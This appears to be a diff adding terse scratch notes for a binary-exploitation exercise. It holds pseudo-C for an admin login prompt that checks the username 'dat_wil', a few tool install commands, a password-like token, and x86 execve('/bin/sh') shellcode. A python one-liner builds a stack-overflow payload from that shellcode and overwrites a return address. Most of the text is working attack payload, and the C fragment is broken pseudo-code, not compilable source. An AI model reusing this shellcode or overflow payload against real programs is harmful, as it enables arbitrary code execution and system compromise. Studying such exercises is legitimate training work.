@@ -1,0 +1,43 @@
+
+void    verify_user_name(){
+    puts("verifying username....\n");
+    return strncmp(a_user_name, "dat_wil", 7);
+}
+
+void    verify_user_pass(){
+
+}
+
+int main(){
+    reserve (64 bytes)
+    char a_user_name[];
+
+    puts("********* ADMIN LOGIN PROMPT *********");
+    printf("Enter Username: ");
+    if (verify_user_name() == 0) {
+        verify_user_pass();
+    }
+    else {
+        puts("Invalid username!");
+    }
+}
+
+///utils
+
+apt update
+apt install binutils
+apt install nasm
+
+
+
+PwBLgNa8p8MTKW57S7zxVAQCxnCpV8JqTTs9XEBv
+
+a = "AAAABBBBCCCCDDDDEEEE"
+a = "\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x50\x89\xe2\x53\x89"
+b = "\xe1\xb0\x0b\xcd\x80bbbb\xd0\x85\x04\x08JJJKKKKLLLLMMMMNNNNOOOOPPPPQQQQRRRRSSSS"
+
+
+(python -c 'print "\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x50\x89\xe2\x53\x89" + 4074*"a" + "\n" + "\xe1\xb0\x0b\xcd\x80I\xd0\x85\x04\x08JJJKKKKLLLLMMMMNNNNOOOOPPPPQQQQRRRRSSSS" + 4047*"b" + "\n"')
+
+
+"\x31\xc0\x50\x68\x2f\x2f\x6c\x73\x68\x2f\x62\x69\x6e\x89\xe3\x50\x89\xe2\x53\x89\xe1\xb0\x0b\xcd\x80"
